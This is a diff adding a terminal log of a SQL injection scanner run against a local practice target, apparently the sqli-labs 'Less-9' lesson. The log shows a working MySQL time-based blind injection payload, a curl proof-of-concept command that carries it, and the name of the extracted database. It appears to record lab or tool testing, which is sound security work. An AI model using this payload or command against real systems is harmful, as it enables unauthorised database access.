@@ -1,0 +1,17 @@
+$ sqlex -u 'http://127.0.0.1:8081/Less-9/?id=1' -t T -b --flush-session --threads 4 --time-sec 2 --current-db
+
+[INFO] testing 'GET' parameter 'id'
+[SUCCESS] 'id' is vulnerable
+  Backend  : MySQL
+  Technique: time-based blind
+  Title    : MySQL >= 5.0.12 time-based blind (query SLEEP)
+  Payload  : 'XOR(SELECT(0)FROM(SELECT(SLEEP(2)))a)XOR'Z
+  Evidence : baseline mean=0.00s stddev=0.00s max=0.00s threshold=1.50s; sleep(0) avg 0.00s, sleep(2) avg 2.00s, sleep(4) 4.00s — delay scales with the injected value
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8081/Less-9/?id=1%27XOR%28SELECT%280%29FROM%28SELECT%28SLEEP%282%29%29%29a%29XOR%27Z'
+
+[INFO] current database: 'security'
+
+[STATS] 79 requests in 44.5s
+
+[exit=0] [wall=44.5s]
